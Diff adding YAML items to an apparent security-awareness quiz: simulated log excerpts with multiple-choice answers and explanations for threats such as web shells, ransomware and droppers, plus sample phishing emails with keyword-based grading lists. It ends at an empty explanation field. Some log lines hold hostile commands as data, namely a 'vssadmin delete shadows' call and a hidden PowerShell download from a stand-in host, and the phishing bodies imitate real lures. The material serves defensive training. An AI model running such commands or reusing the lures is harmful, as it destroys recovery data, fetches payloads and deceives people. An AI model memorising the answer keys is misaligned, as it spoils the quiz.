+    - '2026-11-23 14:26:52 web03: POST /archivos/2026/logo-cache.php 200 312 203.0.113.9 "curl/8.5.0"'
+    - '2026-11-23 14:33:20 web03: GET /img/banner-hogar.png 200 20441 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 14:41:08 web03: GET /css/main.css 200 41277 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 14:52:19 web03: POST /carrito/agregar 200 982 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 15:04:41 web03: GET /js/app.js 200 96004 10.66.8.53 "Mozilla/5.0"'
+    suspicious:
+    - 4
+    junior:
+      question: Which line gives away that the site is executing foreign code?
+      options:
+      - 'The one at 15:04: the app.js is requested late, at the end of the session'
+      - 'The one at 14:26: a POST to a .php inside the uploads folder'
+      - 'The one at 14:11: a POST to the contact form from an internal workstation'
+      - 'The one at 14:33: an image served from another site folder'
+      answer: 1
+    teach: |
+      Three clues together in one line: the destination is a .php file parked in the folder where images are uploaded (executable code shouldn't exist there), the request is a POST returning barely 312 bytes (short command, short response), and the client is curl, not a browser. Everything else in the block is legitimate files fetched with GET. That is the minimum for a web shell (a file the attacker uploads to the server and uses as a remote command backdoor): file upload + execution + automated client.
+  - id: mx-r7
+    title: Early morning firewall permissions
+    ref: bruteforce
+    log:
+    - '2026-11-20 03:09:12 fw01: allow tcp/443 10.66.8.10 <- 198.51.100.66 pkts=42'
+    - '2026-11-20 03:10:41 fw01: allow udp/53 10.66.8.10 <- 10.66.8.12 pkts=6'
+    - '2026-11-20 03:11:07 fw01: allow tcp/445 10.66.8.21 <- 10.66.8.10 pkts=88'
+    - '2026-11-20 03:12:33 fw01: allow tcp/22 10.66.8.30 <- 10.66.8.12 pkts=14'
+    - '2026-11-20 03:13:55 fw01: allow tcp/443 10.66.8.10 <- 198.51.100.66 pkts=37'
+    - '2026-11-20 03:14:07 fw01: block tcp/22 10.66.8.30 <- 203.0.113.9 pkts=842'
+    - '2026-11-20 03:15:19 fw01: allow udp/123 10.66.8.12 <- 10.66.8.1 pkts=4'
+    - '2026-11-20 03:16:02 fw01: allow tcp/443 10.66.8.44 <- 198.51.100.66 pkts=51'
+    - '2026-11-20 03:17:28 fw01: allow tcp/3389 10.66.8.21 <- 10.66.8.10 pkts=23'
+    - '2026-11-20 03:18:44 fw01: allow udp/53 10.66.8.12 <- 10.66.8.10 pkts=8'
+    suspicious:
+    - 5
+    junior:
+      question: Which firewall event escalates to an investigation?
+      options:
+      - 'The one at 03:11: SMB traffic between two internal network servers'
+      - 'The one at 03:17: an RDP connection between two internal network computers'
+      - 'The one at 03:16: 51 packets from an external IP to port 443'
+      - 'The one at 03:14: 842 packets from an external IP to internal port 22'
+      answer: 3
+    teach: |
+      Of the visible lines, the strongest is the one at 03:14: 842 packets from an external IP against tcp/22 (SSH, remote access to a server), when the rest of the log moves between 4 and 88 packets per line. That volume against an access service is consistent with a blind password attempt: brute-force, seen from the firewall.
+
+      Two nuances. The firewall marked it "block": it stopped it, so the next step is to check the destination server to see if there was any successful SSH login from that IP. And it's not the only line that deserves a question: SMB (03:11) and RDP (03:17) between internal servers in the early morning require confirming there was a maintenance window. But a single line of internal traffic isn't enough to escalate; the anomalous volume toward port 22 is an indicator by itself. A strong indicator, not proof: an authorized vulnerability scan also generates high volume.
+  - id: mx-r8
+    title: A workstation's nightly backup
+    ref: ransomware
+    log:
+    - '2026-11-24 03:00:14 estacion-07: respaldo programado: inicio de copia'
+    - '2026-11-24 03:00:31 estacion-07: 4624 sesión de la cuenta de servicio respaldo'
+    - '2026-11-24 03:01:02 estacion-07: 4688 nuevo proceso: svchost.exe -k LocalSystem'
+    - '2026-11-24 03:01:40 estacion-07: lectura de 214 archivos de /documentos/ventas'
+    - '2026-11-24 03:02:11 estacion-07: 4688 nuevo proceso: cmd.exe /c vssadmin delete shadows /all /quiet'
+    - '2026-11-24 03:03:05 estacion-07: escritura de 3 archivos en /documentos/ventas'
+    - '2026-11-24 03:04:22 estacion-07: respaldo programado: copia finalizada (2.1 GB)'
+    - '2026-11-24 07:58:10 estacion-07: 4624 sesión de la usuaria de ventas'
+    - '2026-11-24 08:00:44 estacion-07: 4688 nuevo proceso: excel.exe'
+    - '2026-11-24 08:01:12 estacion-07: 4688 nuevo proceso: outlook.exe'
+    suspicious:
+    - 4
+    junior:
+      question: Which line must you investigate first and why?
+      options:
+      - 'The one at 03:02:11: deletes shadow copies, point of no return'
+      - 'The one at 03:01:02: launches svchost.exe with a service account'
+      - 'The one at 03:04:22: a 2.1 GB copy, larger than the previous day''s'
+      - 'The one at 08:00:44: opens Excel right as the sales day starts'
+      answer: 0
+    teach: |
+      You looked at the intent of the command, not the noise: reading and writing during a backup is business as usual, but `delete shadows /all` turns off the Windows recovery mechanism. The material told you that this is the move prior to encryption — the attacker first ensures there's no going back. It's the line that turns an anomaly into an incident.
+  - id: mx-r9
+    title: Ten DNS queries in twenty seconds
+    ref: dns-tunnel
+    log:
+    - '2026-11-25 09:14:02 dns01: query A api-pagos-empresas.test -> 10.66.8.30 (NOERROR)'
+    - '2026-11-25 09:14:05 dns01: query A correo-electronico.test -> 10.66.8.12 (NOERROR)'
+    - '2026-11-25 09:14:07 dns01: query A cdn-ventas.test -> 10.66.8.44 (NOERROR)'
+    - '2026-11-25 09:14:09 dns01: query TXT f4k9x2m7q1w8z3r6t9y2u4i6o8p1a3s5d7f.g9h2j4k6.test len=512
+      (NOERROR)'
+    - '2026-11-25 09:14:11 dns01: query A descargas-internas.test -> 10.66.8.31 (NOERROR)'
+    - '2026-11-25 09:14:14 dns01: query A boletin-semanal.test -> 10.66.8.50 (NOERROR)'
+    - '2026-11-25 09:14:16 dns01: query A api-pagos-empresas.test -> 10.66.8.30 (NOERROR)'
+    - '2026-11-25 09:14:19 dns01: query A archivos-empresa.test -> 10.66.8.61 (NOERROR)'
+    - '2026-11-25 09:14:21 dns01: query A cdn-ventas.test -> 10.66.8.44 (NOERROR)'
+    - '2026-11-25 09:14:24 dns01: query A correo-electronico.test -> 10.66.8.12 (NOERROR)'
+    suspicious:
+    - 3
+    junior:
+      question: Which query in the block needs to be investigated?
+      options:
+      - 'The one at 09:14:02: queries the payments domain with a NOERROR response'
+      - 'The one at 09:14:14: queries the HR weekly newsletter domain'
+      - 'The one at 09:14:09: a TXT query with a very long random name'
+      - 'The one at 09:14:24: repeats a query made seconds ago'
+      answer: 2
+    teach: |
+      You looked at the shape and size: a subdomain of pure random noise with a 512-byte TXT query (the maximum allowed) is not done by any person or legitimate service. Short A queries to known domains are the backdrop. The material told you that DNS tunneling gives itself away with large queries and generated names, not with resolution errors.
+  - id: mx-r10
+    title: Sessions from an HR workstation
+    ref: insider
+    log:
+    - '2026-11-25 09:02:11 rrhh-01: 4624 sesión de rrhh (inicio de jornada)'
+    - '2026-11-25 10:31:07 rrhh-01: lectura de /expedientes/contratos (área propia)'
+    - '2026-11-25 11:45:52 rrhh-01: escritura de /expedientes/nominas (área propia)'
+    - '2026-11-25 14:20:18 rrhh-01: 4634 cierre de sesión de rrhh'
+    - '2026-11-25 18:04:30 rrhh-01: 4624 sesión de diseno (usuario distinto)'
+    - '2026-11-25 18:47:55 rrhh-01: lectura de /diseno/plantillas (área propia)'
+    - '2026-11-25 21:59:44 rrhh-01: 4624 sesión de rrhh (fuera de horario)'
+    - '2026-11-25 22:48:03 rrhh-01: lectura de 96 archivos en /ventas/presupuestos (área ajena)'
+    - '2026-11-25 22:52:31 rrhh-01: 4634 cierre de sesión de rrhh'
+    - '2026-11-26 08:01:09 rrhh-01: 4624 sesión de rrhh (inicio de jornada)'
+    suspicious:
+    - 7
+    junior:
+      question: Which line needs to be investigated and why?
+      options:
+      - 'The 21:59 line: logs in outside of working hours'
+      - 'The 22:48 line: reads 96 files from another department during night hours'
+      - 'The 10:31 line: reads contract files from their own department'
+      - 'The 18:47 line: a design account reads templates from its own area'
+      answer: 1
+    teach: |
+      You looked at the intersection of two axes: which folder and at what time. Reading files from your own department at 10:31 is normal work; reading 96 files from another section at 22:48 is not. The training material taught you that insider threat is not hunted with a blacklist of prohibited items, but against the user's normal baseline — here the night session just provides the opportunity, but accessing another department's area gives away the intent.
+  - id: mx-r11
+    title: Billing update log
+    ref: supply-chain
+    log:
+    - '2026-11-26 08:00:12 fact-01: inventario: herramienta de facturación v4.2.1 verificada'
+    - '2026-11-26 09:14:03 fact-01: descarga de actualización desde el sitio del vendedor'
+    - '2026-11-26 09:15:47 fact-01: verificación de firma digital: correcta'
+    - '2026-11-26 09:16:20 fact-01: instalación de la actualización v4.3.0'
+    - '2026-11-26 09:18:55 fact-01: hash del instalador ejecutado: 9f3a7c21 (publicado: c71d04be)'
+    - '2026-11-26 09:20:11 fact-01: 4688 nuevo proceso: facturacion.exe'
+    - '2026-11-26 09:21:02 fact-01: conexión saliente a updates-vendedor.test:443 (destino documentado)'
+    - '2026-11-26 09:25:30 fact-01: generación de 12 comprobantes de prueba'
+    - '2026-11-26 10:02:14 fact-01: inventario: sin cambios desde la instalación'
+    - '2026-11-26 11:40:58 fact-01: 4634 cierre de sesión del operador'
+    suspicious:
+    - 4
+    junior:
+      question: Which line confirms that something was tampered with along the way?
+      options:
+      - 'The 09:14:03: downloads an update from the vendor''s site'
+      - 'The 09:15:47: verifies the digital signature of the update'
+      - 'The 09:21:02: opens a connection to the vendor''s site'
+      - 'The 09:18:55: the executed hash does not match the published one'
+      answer: 3
+    teach: |
+      You looked at the physical evidence: the signature was valid (the channel looked legitimate) but the executed hash differs from the published one. That mismatch is the only line that cannot be explained by errors or noise: someone replaced the file after verification. The training material taught you that in a supply chain, trust is audited with hashes, not with the vendor's name.
+  - id: mx-r12
+    title: Workstation processes during the workday
+    ref: priv-esc
+    log:
+    - '2026-11-26 09:02:40 est-11: 4624 sesión de ventas'
+    - '2026-11-26 09:03:15 est-11: 4688 nuevo proceso: chrome.exe (usuario ventas)'
+    - '2026-11-26 09:31:22 est-11: 4688 nuevo proceso: chrome.exe (usuario ventas)'
+    - '2026-11-26 09:44:08 est-11: 4672 privilegios especiales asignados a ventas (cuenta sin administración)'
+    - '2026-11-26 10:02:51 est-11: 4688 nuevo proceso: notepad.exe (usuario ventas)'
+    - '2026-11-26 10:15:33 est-11: 4634 cierre de sesión de ventas'
+    - '2026-11-26 10:16:02 est-11: 4624 sesión de diseno'
+    - '2026-11-26 10:17:44 est-11: 4688 nuevo proceso: illustrator.exe (usuario diseno)'
+    - '2026-11-26 11:04:19 est-11: 4634 cierre de sesión de diseno'
+    - '2026-11-26 12:30:07 est-11: 4688 nuevo proceso: backup-agent.exe (servicio)'
+    suspicious:
+    - 3
+    junior:
+      question: Which line marks the incident?
+      options:
+      - 'The 09:44:08: a standard account receives special privileges'
+      - 'The 09:03:15: opens the browser at the start of the sales shift'
+      - 'The 10:17:44: runs a design program with the design account'
+      - 'The 12:30:07: starts the backup agent as a service'
+      answer: 0
+    teach: |
+      You looked at the gap between the role and the privilege: the "sales" account should only open the browser and spreadsheets, and Event ID 4672 assigns special privileges in the middle of the shift. The training material taught you that this mismatch IS the escalation — you don't need to see the process that exploited it to know that someone elevated their privileges without authorization.
+  - id: mx-r13
+    title: Opening a purchasing document
+    ref: dropper
+    log:
+    - '2026-11-27 10:02:11 comp-03: 4688 nuevo proceso: winword.exe (documento: pedido-8821.docm)'
+    - '2026-11-27 10:02:35 comp-03: winword.exe habilita contenido del documento (aceptado por el usuario)'
+    - '2026-11-27 10:02:38 comp-03: 4688 nuevo proceso: wscript.exe'
+    - '2026-11-27 10:02:41 comp-03: lectura del script embebido en el documento'
+    - '2026-11-27 10:02:44 comp-03: 4688 nuevo proceso: powershell.exe -nop -w hidden (descarga: http://acortador-verificar.test/x7k2)'
+    - '2026-11-27 10:02:49 comp-03: archivo temporal update.tmp creado (182 KB)'
+    - '2026-11-27 10:02:51 comp-03: 4688 nuevo proceso: update.tmp'
+    - '2026-11-27 10:05:12 comp-03: 4624 sesión de compras'
+    - '2026-11-27 10:31:40 comp-03: 4688 nuevo proceso: excel.exe'
+    - '2026-11-27 11:02:55 comp-03: 4634 cierre de sesión de compras'
+    suspicious:
+    - 4
+    junior:
+      question: Which line shows that the document downloaded code?
+      options:
+      - 'The 10:02:11: Word opens an attached .docm order document'
+      - 'The 10:02:44: hidden PowerShell downloads from a short URL'
+      - 'The 10:02:38: wscript.exe may be a system component'
+      - 'The 10:31:40: excel.exe opens later in the same session'
+      answer: 1
+    teach: |
+      You looked at the full chain: document → content enabled → script → download → execution. The line confirming the code download is the PowerShell running with the short URL — everything before that is preparation, and what follows is the payload running. The training material taught you that a dropper is hunted at the point where a known process starts talking to the network to fetch something that runs on its own afterwards.
+  - id: mx-r14
+    title: Late-night connections on a design workstation
+    ref: cryptominer
+    log:
+    - '2026-11-27 02:14:07 est-09: conexión saliente 198.51.100.21:443 establecida'
+    - '2026-11-27 02:14:31 est-09: conexión saliente 198.51.100.21:443 establecida'
+    - '2026-11-27 02:15:02 est-09: 4688 nuevo proceso: diseno-render.exe'
+    - '2026-11-27 02:15:44 est-09: uso de CPU: 98% (proceso diseno-render.exe)'
+    - '2026-11-27 02:16:10 est-09: conexión saliente 192.0.2.55:3333 establecida'
+    - '2026-11-27 02:17:33 est-09: uso de CPU: 71% (proceso diseno-render.exe)'
+    - '2026-11-27 02:18:02 est-09: 4688 nuevo proceso: backup-agent.exe'
+    - '2026-11-27 02:30:19 est-09: uso de CPU: 4% (sistema)'
+    - '2026-11-27 06:59:41 est-09: 4624 sesión de diseno'
+    - '2026-11-27 07:02:15 est-09: 4688 nuevo proceso: chrome.exe'
+    suspicious:
+    - 4
+    junior:
+      question: Which connection reveals unauthorized use of the machine?
+      options:
+      - 'The 02:14:07: opens an outbound connection on port 443'
+      - 'The 02:15:44: CPU spikes to 98% while running the render'
+      - 'The 02:16:10: connects to port 3333, typical of mining pools'
+      - 'The 02:18:02: launches the backup agent in the middle of the night'
+      answer: 2
+    teach: |
+      You looked at the destination, not the volume: port 443 to the same IP is work traffic, and the late-night render fits within the computer's schedule. Port 3333 to an external IP at 02:16 has no business justification — that port is the default language of mining pools. The training material taught you that a miner gives itself away by where it communicates, not by how much it processes.
+  - id: mx-r15
+    title: A full day of catalog requests
+    ref: webshell
+    log:
+    - '2026-11-28 08:02:14 web01: GET /imagenes/catalogo.png 200 84KB from 198.51.100.10'
+    - '2026-11-28 08:14:33 web01: GET /productos/lista 200 22KB from 198.51.100.10'
+    - '2026-11-28 09:47:02 web01: POST /contacto/envio 200 1KB from 192.0.2.77'
+    - '2026-11-28 03:14:08 web01: POST /uploads/imagenes/resultado.aspx 200 18 from 198.51.100.99'
+    - '2026-11-28 08:03:19 web01: GET /imagenes/catalogo.png 200 84KB from 198.51.100.10'
+    - '2026-11-28 09:15:52 web01: GET /productos/ficha-4471 200 9KB from 192.0.2.77'
+    - '2026-11-28 11:40:27 web01: GET /css/base.css 200 4KB from 198.51.100.10'
+    - '2026-11-28 12:04:36 web01: POST /contacto/envio 200 1KB from 192.0.2.77'
+    - '2026-11-28 14:22:09 web01: GET /imagenes/banner.png 200 310KB from 198.51.100.10'
+    - '2026-11-28 15:58:44 web01: GET /productos/lista 200 22KB from 192.0.2.77'
+    suspicious:
+    - 3
+    junior:
+      question: Which line needs to be investigated?
+      options:
+      - 'The 03:14:08: an 18-byte POST to an .aspx file at 3 in the morning'
+      - 'The 09:47:02: a POST to the contact form from a known IP'
+      - 'The 08:14:33: the product list is requested twice during the day'
+      - 'The 14:22:09: a 310 KB banner is served, a heavy file'
+      answer: 0
+    teach: |
+      You looked at three anomalies on the same line: an off-hours time, an IP that doesn't appear again all day, and a tiny POST to an admin page that nobody should touch via HTTP. It's the classic signature of a web shell: the attacker uploads their backdoor via an upload path and triggers it with minimal text. The training material taught you that the attack isn't seen in the volume, but in the who, when, and what endpoint is being touched.
+  phishing:
+  - id: mx-p1
+    title: Your account will be closed in 24 hours
+    technique: urgencia
+    email:
+      from: notificaciones@seguro-cuenta-48h.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Tu cuenta se cerrará en 24 horas
+      body: |
+        Estimada Lucía:
+
+        Detectamos actividad inusual en tu cuenta. Si no verificás tu
+        identidad en las próximas 24 horas, tu acceso quedará
+        suspendido de forma permanente.
+
+        Ingresá desde el enlace y confirmá tus datos para evitar el
+        cierre.
+
+        — Equipo de Seguridad
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Prize phishing
+      - 'Legitimate: security notice with a deadline'
+      - Authority phishing
+      - Urgency phishing
+      answer: 3
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - urgen
+        - apremi
+        - presion
+        - apur
+        - prisa
+        - amenaza
+        - miedo
+        - urgent
+        - 'rush '
+        - 'pressure '
+        - urgency
+        - 'hurry '
+        - threat
+        - fear
+        - rush
+        - pressur
+        - hurry
+        - time limit
+      - - dominio
+        - remitente
+        - suplant
+        - falsific
+        - no coincide
+        - canal
+        - sospechos
+        - spoof
+        - link
+        - url
+        - domain
+        - sender
+        - 'spoof '
+        - 'fake '
+        - mismatch
+        - channel
+        - suspicious
+        - fake
+        - not match
+        - doesn't match
+        - address
+    teach: |
+      You looked at three things: the sender is not our domain, the deadline is artificial ("24 hours" or "permanent suspension") and everything is resolved through a link. The urgency exists so you don't think: the attacker competes with your time, not your judgment. Verification is never done by clicking the link they sent you — it's done through the channel you already know.
+  - id: mx-p2
+    title: Transfer before the bank closes
+    technique: autoridad
+    email:
+      from: direccion@comercio-sur.test
+      to: contabilidad@comercio-sur.test
+      subject: Transferencia antes de que cierre el banco
+      body: |
+        Equipo de contabilidad:
+
+        Necesito que antes de las 17:00 se liquide la quincena al
+        proveedor nuevo (cuenta 4455-7788). Es una operación que aprobé
+        yo, sin comité.
+
+        No consultes a nadie sobre esto: es confidencial y la cerramos
+        el lunes.
+
+        Martín Roldán
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - 'Legitimate: direct management request'
+      - Authority phishing
+      - Urgency phishing
+      - Prize phishing
+      answer: 1
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - autoridad
+        - jerarqu
+        - gerente
+        - gerencia
+        - rango
+        - suplant
+        - impersona
+        - se hace pasar
+        - bec
+        - 'authority '
+        - 'hierarchy '
+        - manager
+        - 'management '
+        - range
+        - 'spoof '
+        - 'impersonate '
+        - 'posing as '
+        - authority
+        - hierarch
+        - management
+        - boss
+        - director
+        - ceo
+        - rank
+        - spoof
+        - impersonat
+        - posing as
+        - pretend
+      - - circuito
+        - proceso de
+        - verificacion
+        - confirmacion
+        - secreto
+        - sigilo
+        - saltar
+        - saltea
+        - omit
+        - circuit
+        - process
+        - verification
+        - confirmation
+        - secret
+        - secrecy
+        - skip
+        - skips
+        - bypass
+        - approval
+        - verif
+        - confirm
+        - secre
+        - confidential
+        - no committee
+    teach: |
+      The email appeals to rank: "I approved this" and "don't consult anyone." That's not management, it's the authority technique trying to make you bypass controls. No real payment request relies on secrecy — payments are validated through the proper channel, with dual confirmation, regardless of who signs off. The detail that gives it away is precisely the one asking to bypass the process.
+  - id: mx-p3
+    title: 10 out of 100 users lost their password
+    technique: prueba social
+    email:
+      from: no-responder@beneficios-empleados.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 10 de cada 100 usuarios perdieron su contraseña
+      body: |
+        ¿Sabías que 10 de cada 100 usuarios son hackeados por no
+        cambiar su contraseña?
+
+        Vos sos de los pocos que todavía no la actualizó.
+
+        Actualizala ahora desde el enlace y quedate entre los que se
+        protegen.
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Social proof phishing
+      - Urgency phishing
+      - 'Legitimate: internal password campaign'
+      - Personalization phishing
+      answer: 0
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - prueba social
+        - mayoria
+        - estadistic
+        - porcentaje
+        - los demas
+        - manada
+        - rebano
+        - social proof
+        - majority
+        - statistic
+        - percentage
+        - others
+        - herd
+        - flock
+        - everyone
+        - crowd
+        - peer
+      - - dominio
+        - remitente
+        - externo
+        - tercero
+        - no es interno
+        - canal interno
+        - falso
+        - suplant
+        - sospechos
+        - domain
+        - sender
+        - external
+        - third party
+        - not internal
+        - internal channel
+        - fake
+        - 'spoof '
+        - suspicious
+        - third-party
+        - spoof
+    teach: |
+      The phrase "10 out of 100" is the social proof technique: the decision relies on what supposedly everyone else is doing, and it also places you in the losing group ("one of the few who didn't change it"). No security team measures your password with percentages like that or writes to rush you — and if they did, the campaign would go through the internal channel, not from a third-party domain.
+  - id: mx-p4
+    title: 'You won an iPhone: claim it in 24 hours'
+    technique: premio
+    email:
+      from: premios@sorteo-clientes-sur.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 'Ganaste un iPhone: reclamalo en 24 hs'
+      body: |
+        Felicitaciones, Lucía:
+
+        Tu correo fue elegido en el sorteo de fin de año. Solo quedan
+        3 premios por reclamar.
+
+        Ingresá tus datos y la dirección de entrega antes de que venza
+        el plazo.
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Authority phishing
+      - 'Legitimate: loyalty reward'
+      - Phishing via prize or scarcity
+      - Social proof phishing
+      answer: 2
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - escasez
+        - recompensa
+        - cebo
+        - anzuelo
+        - senuelo
+        - gancho
+        - gratis
+        - codicia
+        - incentivo
+        - scarcity
+        - reward
+        - bait
+        - hook
+        - decoy
+        - lure
+        - free
+        - greed
+        - incentive
+        - prize
+      - - participa
+        - inscrib
+        - dominio
+        - remitente
+        - sospechos
+        - robo
+        - robar
+        - identidad
+        - captur
+        - recolect
+        - participate
+        - sign up
+        - domain
+        - sender
+        - suspicious
+        - theft
+        - steal
+        - identity
+        - capture
+        - harvest
+        - participat
+        - signed up
+        - collect
+    teach: |
+      Two levers on the same body: the unearned prize (no one asked you to participate) and manufactured scarcity ("only 3 left"). The final request — entering details in a link — is the tip of the spear: the prize is the bait, your data is the objective. No real sweepstakes asks you to identify yourself in a link sent by email without prior registration.
+  - id: mx-p5
+    title: An incident notification on your device with a one-hour deadline
+    technique: miedo
+    email:
+      from: alerta-seguridad@monitoreo-equipos.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Ransomware detectado en tu equipo
+      body: |
+        Tu equipo WIN-LUCIA presenta señales de un ransomware:
+        archivos abiertos sin permiso y procesos inusuales.
+
+        Si no descargás la herramienta de remediación en 1 hora, el
+        cifrado será irreversible.
+
+        Descargá el parche ahora mismo.
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Prize phishing
+      - Urgency phishing
+      - 'Legitimate: IT department notice'
+      - Phishing via fear
+      answer: 3
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - miedo
+        - panico
+        - alarma
+        - amenaza
+        - temor
+        - susto
+        - intimid
+        - fear
+        - panic
+        - alarm
+        - threat
+        - scare
+        - intimidate
+        - intimidat
+        - frighten
+      - - ejecutable
+        - malware
+        - troyan
+        - soporte
+        - canal
+        - dominio
+        - remitente
+        - instal
+        - executable
+        - trojan
+        - support
+        - channel
+        - domain
+        - sender
+        - exe
+        - install
+        - download
+    teach: |
+      The email doesn't ask for interest, it asks for panic: ransomware on your machine and a one-hour window to "avoid irreversible encryption." Fear turns off checking — and the request is exactly what someone who wants an executable from you would do: download and run. The detail that gives it away is the logistics: IT never sends remediation tools by email to end users with threats and deadlines, intervention happens through the support channel.
+  - id: mx-p6
+    title: Lucia, your November invoice 88214
+    technique: personalización
+    email:
+      from: facturacion@logistica-sur-2026.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Lucía, tu factura 88214 de noviembre
+      body: |
+        Hola Lucía Fernández:
+
+        Adjuntamos la factura 88214 a nombre de Comercio Sur S.A. por
+        el envío del 12/11 al depósito de Av. Rivera 4455.
+
+        El vencimiento es en 5 días hábiles. Ingresá al portal para
+        descargar el PDF.
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Personalization phishing
+      - 'Legitimate: invoice with real data'
+      - Prize phishing
+      - Authority phishing
+      answer: 0
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - personaliz
+        - datos propios
+        - datos reales
+        - conoce
+        - informacion previa
+        - filtrad
+        - spear
+        - dirigido
+        - a medida
+        - conocen
+        - mencionan
+        - personalize
+        - own data
+        - real data
+        - knows
+        - prior information
+        - leak
+        - targeted
+        - custom
+        - they know
+        - mention
+        - personalis
+        - real details
+        - your data
+        - personal data
+        - personal details
+        - previous information
+        - tailored
+      - - dominio
+        - remitente
+        - sospechos
+        - suplant
+        - enlace
+        - link
+        - url
+        - verific
+        - domain
+        - sender
+        - suspicious
+        - 'spoof '
+        - verify
+        - spoof
+        - verif
+    teach: |
+      The email contains your data: full name, invoice, warehouse address — it seems impossible to invent, and that's precisely why it works. That data comes from leaks or purchased databases; personalization only exists to lower your defenses before the final request, which is logging into a "portal." Notice the order: first they convince you with your own stuff, then they pass you the link. What you always verify is the link's domain, not the truthfulness of your own data.
+  - id: mx-p7
+    title: 'Invoice 8821 due today: immediate payment'
+    technique: urgencia
+    email:
+      from: cobranzas@facturas-vencidas-48hs.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 'Factura 8821 vence hoy: pago inmediato'
+      body: |
+        Estimado equipo de Comercio Sur:
+
+        La factura 8821 por servicios vence hoy a las 17:00 y no
+        registra pago. De no acreditarse antes del cierre, el
+        servicio quedará suspendido y se aplicará un recargo
+        automático del 15%.
+
+        Ingresá al portal y liquidá la deuda para evitar la
+        suspensión.
+
+        — Cobranzas
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Authority phishing
+      - Urgency phishing
+      - 'Legitimate: collections notice'
+      - Prize phishing
+      answer: 1
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - urgen
+        - apremi
+        - presion
+        - apur
+        - prisa
+        - contra reloj
+        - miedo
+        - amenaza
+        - urgent
+        - 'rush '
+        - 'pressure '
+        - urgency
+        - 'hurry '
+        - 'against the clock '
+        - fear
+        - threat
+        - rush
+        - pressur
+        - hurry
+        - against the clock
+      - - plazo
+        - castigo
+        - sancion
+        - penaliz
+        - dominio
+        - remitente
+        - sospechos
+        - no consult
+        - sin tiempo
+        - verific
+        - falso
+        - deadline
+        - penalty
+        - sanction
+        - fine
+        - domain
+        - sender
+        - suspicious
+        - no check
+        - no time
+        - verify
+        - fake
+        - penalt
+        - surcharge
+        - verif
+    teach: |
+      You looked at the clock and the attached threat: a date closing today and an automatic penalty if you don't pay now. The material told you that urgency works because it takes away your time to verify — no one calls the supposed collector with the deadline breathing down their neck. The clue isn't the amount (it could be real) but the deadline designed so you won't check.
+  - id: mx-p8
+    title: 'Your package is held: pay the tax or it gets destroyed'
+    technique: miedo
+    email:
+      from: aduana@envios-retenidos-ley.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 'Tu paquete retenido: paga el impuesto o se destruye'
+      body: |
+        Aviso de la Aduana Central:
+
+        Tu envío internacional quedó retenido por falta de pago del
+        impuesto de importación. Si en 24 horas no abonás los
+        $45.000, el paquete será destruido según el artículo 214 y
+        no podrás reclamar.
+
+        Pagá aquí mismo para liberar la entrega:
+        https://aduana-pagos-liberacion.test/pago
+
+        — Aduana Central
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Prize phishing
+      - 'Legitimate: customs notice'
+      - Phishing via fear
+      - Authority phishing
+      answer: 2
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - miedo
+        - amenaza
+        - intimid
+        - temor
+        - coaccion
+        - presion
+        - autoridad
+        - suplant
+        - urgen
+        - fear
+        - threat
+        - intimidate
+        - coercion
+        - 'pressure '
+        - 'authority '
+        - 'spoof '
+        - urgent
+        - intimidat
+        - coerc
+        - pressur
+        - authority
+        - spoof
+        - impersonat
+        - scare
+      - - dominio
+        - oficial
+        - remitente
+        - enlace
+        - link
+        - sospechos
+        - verific
+        - falso
+        - url
+        - domain
+        - official
+        - sender
+        - suspicious
+        - verify
+        - fake
+    teach: |
+      You looked at the promised punishment: destruction in 24 hours with no possibility of appeal. The material told you that fear rushes the decision, but here the hard clue is different: customs never charges via an email link — tax payment is done through the official channel. The threat only serves to make you skip verifying the domain.
+  - id: mx-p9
+    title: 'Climate survey: 300 people have already responded'
+    technique: prueba social
+    email:
+      from: rrhh@comercio-sur.test
+      to: equipo@comercio-sur.test
+      subject: 'Encuesta de clima: ya 300 personas respondieron'
+      body: |
+        Equipo:
+
+        La encuesta de clima laboral ya lleva 300 respuestas. El
+        87% calificó la gestión como excelente y sólo falta tu
+        opinión para cerrar el informe anual.
+
+        Respondé en menos de 2 minutos:
+        https://encuestas-clima.interno-avisos.test/form
+
+        El cierre es mañana. ¡Sumate!
+
+        — Recursos Humanos
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Social proof phishing
+      - Prize phishing
+      - 'Legitimate: HR survey'
+      - Urgency phishing
+      answer: 0
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - prueba social
+        - mayoria
+        - los demas
+        - rebano
+        - manada
+        - conformidad
+        - presion de grupo
+        - estadistic
+        - social proof
+        - majority
+        - others
+        - flock
+        - herd
+        - conformity
+        - peer pressure
+        - statistic
+        - percentage
+        - everyone
+        - crowd
+      - - dominio
+        - externo
+        - remitente
+        - falso
+        - suplant
+        - sospechos
+        - ajeno
+        - no pertenece
+        - otro dominio
+        - domain
+        - external
+        - sender
+        - fake
+        - 'spoof '
+        - suspicious
+        - does not belong
+        - other domain
+        - spoof
+        - not belong
+        - doesn't belong
+        - another domain
+    teach: |
